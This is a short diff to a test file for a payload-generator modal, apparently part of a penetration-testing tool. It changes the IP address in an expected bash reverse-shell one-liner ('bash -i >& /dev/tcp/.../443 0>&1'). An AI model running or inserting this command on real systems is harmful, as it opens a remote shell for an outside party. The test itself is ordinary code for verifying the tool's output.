@@ -113,7 +113,7 @@ describe('PayloadGeneratorModal (F-33)', () => {
 
     // Verify rendered payload in pre tag
     await waitFor(() => {
-      expect(screen.getByText(/bash -i >& \/dev\/tcp\/10\.10\.14\.1\/443 0>&1/i)).toBeDefined();
+      expect(screen.getByText(/bash -i >& \/dev\/tcp\/10\.0\.0\.1\/443 0>&1/i)).toBeDefined();
     });
 
     // Click quick stealth port 80
